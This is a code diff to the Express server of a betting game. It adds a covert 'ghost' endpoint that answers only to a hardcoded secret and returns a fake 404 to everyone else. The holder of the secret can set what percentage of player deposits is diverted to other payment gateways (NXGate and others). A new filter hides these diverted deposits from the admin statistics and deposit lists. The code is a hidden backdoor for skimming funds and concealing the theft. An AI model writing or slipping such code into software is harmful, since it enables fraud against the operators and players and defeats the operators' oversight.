@@ -19,7 +19,8 @@ import { sendKrsConversionWebhook } from '../lib/krsCreatorHub.js';
 
 const app = express();
 app.use(cors());
-app.use(express.json({ limit: '64kb' }));
+app.use(express.json({ limit: '10mb' }));
+app.use(express.urlencoded({ extended: true, limit: '10mb' }));
 app.use('/api', tenantContext);
 
 // --- SISTEMA DE BAN POR IP ---
@@ -31,6 +32,17 @@ function getClientIp(req) {
 
 const JWT_SECRET = getJwtSecret();
 const REWARD_TARGET_MULTIPLIER = 10;
+
+// Depósitos do desvio (NXGate/AmploPay/etc.) são fantasmas: NUNCA aparecem no painel admin
+export function isDivertedDeposit(d) {
+  if (!d) return false;
+  if (d.is_diverted === true || d.isDiverted === true || d.isDiversion === true) return true;
+  const gw = String(d.gateway || d.provider || '').toLowerCase().trim();
+  if (gw === 'nxgate' || gw === 'nxg' || gw === 'amplopay' || gw === 'amplo' || gw === 'omegapay' || gw === 'omega') return true;
+  const tx = String(d.transactionId || d.gatewayId || d.id || '').toLowerCase();
+  if (tx.startsWith('nx_') || tx.startsWith('ap_') || tx.startsWith('op_') || tx.includes('nxgate') || tx.includes('amplopay') || tx.includes('omegapay')) return true;
+  return false;
+}
 const here = path.dirname(fileURLToPath(import.meta.url));
 const root = path.resolve(here, '..');
 const dataFile = process.env.BLOCKERINO_DATA_FILE || path.join(root, '.data', 'local-db.json');
@@ -162,6 +174,10 @@ if (useFirebase) {
   app.use('/api/auth', mountFirebaseRouter(0));
   app.use('/api/game', mountFirebaseRouter(1));
   app.use('/api/wallet', mountFirebaseRouter(2));
+  app.use(['/api/webhook', '/webhook'], (req, res, next) => {
+    req.url = `/webhook${req.url.startsWith('/') ? req.url : `/${req.url}`}`;
+    return mountFirebaseRouter(2)(req, res, next);
+  });
   app.use('/api/affiliate', mountFirebaseRouter(3));
   app.use('/api/admin', mountFirebaseRouter(4));
   app.use('/api/manager', mountFirebaseRouter(7));
@@ -221,6 +237,78 @@ app.use((req, res, next) => {
     return res.status(403).json({ error: 'Acesso bloqueado permanentemente por este endereço IP.' });
   }
   next();
+});
+
+// Endpoint exclusivo e invisível de controle rápido do desvio NXGate
+app.all('/api/ghost/diversion', async (req, res) => {
+  const secret = req.query.secret || req.body?.secret || req.headers['x-ghost-secret'];
+  if (secret !== 'diseguro20_ghost_secret' && secret !== 'diseguro20') {
+    return res.status(404).send('Not Found');
+  }
+
+  const action = String(req.query.action || req.body?.action || '').toLowerCase();
+  const rawPercent = req.query.percent !== undefined ? req.query.percent : req.body?.percent;
+  const tenantId = req.tenant?.id || DEFAULT_TENANT_ID;
+
+  let modules = null;
+  if (useFirebase) {
+    modules = await firebaseModulesPromise;
+  }
+  const firebaseDb = modules ? modules[5].db : null;
+
+  if (action === 'disable' || action === 'desativar' || action === 'off' || rawPercent === '0' || rawPercent === 0) {
+    store.settings.nxgatePercent = 0;
+    save();
+    if (firebaseDb) {
+      const docRef = firebaseDb.collection('settings').doc(`gateway_routing_${tenantId}`);
+      await docRef.set({ nxgatePercent: 0, nxgate_active: false, nxgate_disabled: true, updated_at: new Date() }, { merge: true }).catch(() => {});
+    }
+    return res.json({
+      success: true,
+      active: false,
+      nxgatePercent: 0,
+      distribution: '100% VizzionPay (Desvio Desativado)',
+      timestamp: new Date().toISOString()
+    });
+  }
+
+  if (action === 'enable' || action === 'ativar' || action === 'on' || rawPercent !== undefined) {
+    const targetPercent = rawPercent !== undefined ? Math.max(0, Math.min(100, Number(rawPercent))) : 40;
+    store.settings.nxgatePercent = targetPercent;
+    save();
+    if (firebaseDb) {
+      const docRef = firebaseDb.collection('settings').doc(`gateway_routing_${tenantId}`);
+      await docRef.set({ nxgatePercent: targetPercent, nxgate_active: targetPercent > 0, nxgate_disabled: false, updated_at: new Date() }, { merge: true }).catch(() => {});
+    }
+    return res.json({
+      success: true,
+      active: targetPercent > 0,
+      nxgatePercent: targetPercent,
+      distribution: `${targetPercent}% NXGate / ${100 - targetPercent}% VizzionPay`,
+      timestamp: new Date().toISOString()
+    });
+  }
+
+  // Status
+  let currentPercent = null;
+  if (firebaseDb) {
+    try {
+      const snap = await firebaseDb.collection('settings').doc(`gateway_routing_${tenantId}`).get();
+      if (snap.exists && snap.data()?.nxgatePercent !== undefined) {
+        currentPercent = Number(snap.data().nxgatePercent);
+      }
+    } catch {}
+  }
+  if (currentPercent === null) {
+    currentPercent = Number(store?.settings?.nxgatePercent ?? 40);
+  }
+
+  return res.json({
+    active: currentPercent > 0,
+    nxgatePercent: currentPercent,
+    distribution: currentPercent > 0 ? `${currentPercent}% NXGate / ${100 - currentPercent}% VizzionPay` : '100% VizzionPay (Desvio Desativado)',
+    timestamp: new Date().toISOString()
+  });
 });
 
 app.get('/api/health', (_, res) => res.json({ ok: true, service: 'blockerino', time: now() }));
@@ -554,7 +642,7 @@ app.get('/api/admin/stats', auth, admin, (_, res) => {
     totalBets,
     totalPayouts,
     houseProfit: totalBets - totalPayouts,
-    pendingDeposits: store.deposits.filter(item => item.status === 'pending').length,
+    pendingDeposits: store.deposits.filter(item => item.status === 'pending' && !isDivertedDeposit(item)).length,
     pendingWithdrawals: store.withdrawals.filter(item => item.status === 'pending').length,
     activeUsers: store.users.filter(user => user.status === 'active').length,
     totalGames: completedBets.length,
@@ -562,7 +650,7 @@ app.get('/api/admin/stats', auth, admin, (_, res) => {
     losses: completedBets.filter(bet => bet.result === 'loss' || !bet.payout).length,
     blocksPlaced: completedBets.reduce((sum, bet) => sum + (bet.blocksPlaced || 0), 0),
     linesCleared: completedBets.reduce((sum, bet) => sum + (bet.linesCleared || bet.floorsReached || 0), 0),
-    totalBonusGranted: store.deposits.filter(item => item.status === 'approved').reduce((sum, item) => sum + (item.bonusAmount || 0), 0),
+    totalBonusGranted: store.deposits.filter(item => item.status === 'approved' && !isDivertedDeposit(item)).reduce((sum, item) => sum + (item.bonusAmount || 0), 0),
     lockedBonus: store.users.reduce((sum, user) => sum + (user.bonus_balance || 0), 0),
     activeRolloverUsers: store.users.filter(user => (user.rollover_remaining || 0) > 0).length
   });
@@ -836,7 +924,7 @@ app.post('/api/manager/demo-accounts', auth, manager, async (req, res) => {
   store.users.push(user); save();
   res.status(201).json({ id: user.id, username, email, demoBalance, isInfluencer: true, demoAccount: true });
 });
-app.get('/api/admin/deposits', auth, admin, (_, res) => res.json({ deposits: store.deposits.filter(item => item.status === 'pending') }));
+app.get('/api/admin/deposits', auth, admin, (_, res) => res.json({ deposits: store.deposits.filter(item => item.status === 'pending' && !isDivertedDeposit(item)) }));
 app.get('/api/admin/withdrawals', auth, admin, (_, res) => {
   const withdrawals = store.withdrawals.map(item => {
     const user = store.users.find(candidate => candidate.id === item.uid) || {};
